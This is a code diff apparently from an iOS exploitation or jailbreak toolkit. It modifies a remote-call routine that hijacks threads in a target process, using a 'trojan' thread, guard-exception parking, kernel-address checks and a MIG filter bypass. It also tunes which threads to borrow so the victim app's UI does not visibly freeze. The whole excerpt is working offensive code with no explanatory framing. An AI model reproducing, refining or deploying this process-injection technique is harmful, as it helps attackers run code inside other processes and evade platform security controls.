@@ -774,6 +774,11 @@ static void rc_prepare_exception_reply(uint64_t threadAddr)
     if (!terminus_is_active() || off_thread_machine_flags == 0 || off_thread_options == 0) {
         return;
     }
+    if (g_RC_creatingExtraThread && !g_RC_originalThreadOnly &&
+        is_kaddr_valid(g_RC_callThreadAddr) && threadAddr == g_RC_callThreadAddr) {
+        rc_clear_in_mach_exception_on(threadAddr);
+        return;
+    }
     uint64_t seen[16];
     int n = 0;
     uint64_t roots[3] = { threadAddr, g_RC_trojanThreadAddr, g_RC_callThreadAddr };
@@ -3002,8 +3007,18 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
         // Park an active non-signer thread via EXC_GUARD on secondExceptionPort,
         // avoiding TRO-swap on thread_suspend/set_state/resume (which only operate
         // on thread_t, not t_tro).
+        // Never borrow firstThread (host compositor main thread) or early startup threads
+        // (such as UIKit eventfetch) first: traverse task threads in reverse order so tail
+        // worker threads are tried before falling back to g_RC_threadList[1].
         NSMutableArray<NSNumber *> *candidates = [NSMutableArray new];
         NSArray<NSNumber *> *allThreads = collect_all_task_threads(g_RC_taskAddr);
+        for (NSNumber *n in [allThreads reverseObjectEnumerator]) {
+            uint64_t a = n.unsignedLongLongValue;
+            if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
+                ![g_RC_threadList containsObject:n] && ![candidates containsObject:n]) {
+                [candidates addObject:n];
+            }
+        }
         for (NSNumber *n in g_RC_threadList) {
             uint64_t a = n.unsignedLongLongValue;
             if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
@@ -3011,15 +3026,6 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
                 [candidates addObject:n];
             }
         }
-        for (NSNumber *n in allThreads) {
-            uint64_t a = n.unsignedLongLongValue;
-            if (is_kaddr_valid(a) && a != g_RC_trojanThreadAddr && a != firstThread &&
-                ![candidates containsObject:n]) {
-                [candidates addObject:n];
-            }
-        }
-        // Never borrow firstThread (host compositor main thread): parking it at
-        // FAKE_PC_TROJAN freezes UI runloop and app launch transitions.
 
         if (useMigFilterBypass)
             mig_bypass_resume();
@@ -3042,7 +3048,7 @@ int init_remote_call(const char* process, bool useMigFilterBypass) {
             }
 
             ExceptionMessage callExc = {0};
-            if (!wait_exception(secondExceptionPort, &callExc, 400, false)) {
+            if (!wait_exception(secondExceptionPort, &callExc, 250, false)) {
                 clear_guard_exception(cand);
                 // Reap any boundary trap and return unchanged so candidate isn't wedged.
                 ExceptionMessage late = {0};
